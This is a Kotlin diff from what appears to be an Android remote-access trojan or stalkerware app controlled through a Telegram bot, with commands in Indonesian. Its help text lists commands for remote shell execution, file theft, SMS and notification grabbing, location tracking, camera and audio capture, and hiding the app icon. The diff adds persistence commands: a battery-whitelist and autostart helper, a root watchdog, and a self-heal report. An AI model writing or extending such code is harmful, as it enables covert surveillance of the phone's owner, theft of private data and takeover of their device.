@@ -19,7 +19,7 @@ private const val HELP = """perintah:
 /notif /grab /clr /ls [dir] /cat <file> /get <file> /dir
 /sh <cmd> /info /loc /cam [front] /rec [detik]
 /sms [n] /apps /open <url|pkg> /wake /lock /vol up|down|mute
-/id /cfg <token> <chatid> /stop /restart
+/id /cfg <token> <chatid> /stop /restart /heal /autostart /rootwatch
 /icon_on /icon_off /mirror on|off [fps]
 kirim file/foto/voice ke bot = masuk folder /dir"""
 
@@ -233,8 +233,17 @@ object Cmd {
                 if (tok.isEmpty() || cid == 0L) Bot.text(c, "pakai: /cfg <token> <chatid>")
                 else { Cfg.save(c, tok, cid); Bot.text(c, "config tersimpan") }
             }
-            "stop" -> { Bot.stop(); Bot.text(c, "loop berhenti (/restart untuk hidupkan)") }
-            "restart" -> { Bot.stop(); Thread.sleep(600); Bot.start(c); Bot.text(c, "loop restart") }
+            "stop" -> { Cfg.setWant(c, false); Bot.stop()
+                        Bot.text(c, "loop berhenti, /restart buat hidup lagi") }
+            "restart" -> { Cfg.setWant(c, true); Bot.stop(); Thread.sleep(400)
+                           Bot.start(c); Bot.text(c, "loop restart") }
+            "heal" -> Bot.text(c, Keep.report(c))
+            "autostart" -> {
+                Keep.battery(c)
+                Bot.text(c, if (Keep.oem(c)) "whitelist baterai + halaman autostart dibuka"
+                            else "nggak ada halaman autostart khusus, cek manual")
+            }
+            "rootwatch" -> { Keep.rootWatch(c); Bot.text(c, "watchdog root dipasang") }
             "ss" -> {
                 val b = Shot.grab(c)
                 if (b == null) Bot.text(c, "gagal ss: aktifkan aksesibilitas (Android 11+) atau root")
